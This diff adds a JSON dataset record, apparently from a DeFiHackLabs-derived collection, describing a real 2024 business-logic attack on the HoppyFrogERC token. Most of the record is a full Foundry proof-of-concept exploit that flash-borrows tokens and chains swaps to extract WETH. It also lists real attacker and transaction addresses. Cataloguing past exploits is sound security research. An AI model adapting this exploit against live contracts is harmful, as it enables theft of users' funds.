@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240402_hoppyfrogerc",
+  "slug": "hoppyfrogerc_businesslogicfl",
+  "vuln_type": "business logic flaw",
+  "protocol_name": "HoppyFrogERC",
+  "attack_date": "2024-04-02",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "HoppyFrogERC - business logic flaw - Lost: ~0.3 ETH - Lost: ~0.3 ETH",
+  "poc_template": "pragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo -- Total Lost : ~0.3 ETH\n// TX : https://app.blocksec.com/explorer/tx/eth/0x6fb7f8e9eb09d6ae17dbe82b2b42f46f64fb9c3197438b68ecf03e832d5fc791\n// Attacker : https://etherscan.io/address/0x676c3262e8f0fba0031a93ea74ff801b99ac177b\n// Attack Contract : https://etherscan.io/address/0xc976ed4b25e1e7019ff34fb54f4e63b1550b70c3\n// GUY : https://x.com/ChainAegis/status/1775351437410918420\n\ncontract Exploit is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    Uni_Pair_V3 Pair = Uni_Pair_V3(0xaA6f337f16E6658d9c9599c967D3126051b6c726);\n    IERC20 Hoppy = IERC20(0xE5c6F5fEF89B64f36BfcCb063962820136bAc42F);\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    Uni_Router_V2 Router = Uni_Router_V2(0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D);\n\n    function setUp() external {\n        cheats.createSelectFork(\"mainnet\", 19_570_744);\n    }\n\n    function testExploit() external {\n        emit log_named_decimal_uint(\"[Begin] Attacker WETH before exploit\", WETH.balanceOf(address(this)), 18);\n        uint256 amount = Hoppy.balanceOf(address(Pair));\n        Pair.flash(address(this), 0, amount, \"123\");\n        emit log_named_decimal_uint(\"[End] Attacker WETH after exploit\", WETH.balanceOf(address(this)), 18);\n    }\n\n    function uniswapV3FlashCallback(uint256 amount0, uint256 amount1, bytes calldata data) external {\n        Hoppy.approve(address(Router), type(uint256).max);\n        swap_token_to_token(address(Hoppy), address(WETH), 3_071_435_167_652_113_869_853);\n        Hoppy.transfer(address(Hoppy), 206_900_000_001_000_000_000);\n        swap_token_to_token(address(Hoppy), address(WETH), 4_206_900_000_000_000_000_000);\n        swap_token_to_ExactToken(\n            7_560_087_519_329_645_008_552, address(WETH), address(Hoppy), 3_907_363_705_363_283_233\n        );\n        Hoppy.transfer(address(msg.sender), 7_560_087_519_329_645_008_552);\n    }\n\n    function swap_token_to_token(address a, address b, uint256 amount) internal {\n        IERC20(a).approve(address(Router), amount);\n        address[] memory path = new address[](2);\n        path[0] = address(a);\n        path[1] = address(b);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(amount, 0, path, address(this), block.timestamp);\n    }\n\n    function swap_token_to_ExactToken(uint256 amountout, address a, address b, uint256 amountInMax) public payable {\n        IERC20(a).approve(address(Router), amountInMax);\n        address[] memory path = new address[](2);\n        path[0] = address(a);\n        path[1] = address(b);\n        Router.swapTokensForExactTokens(amountout, amountInMax, path, address(this), block.timestamp + 120);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-04/HoppyFrogERC_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~0.3 ETH"
+  }
+}
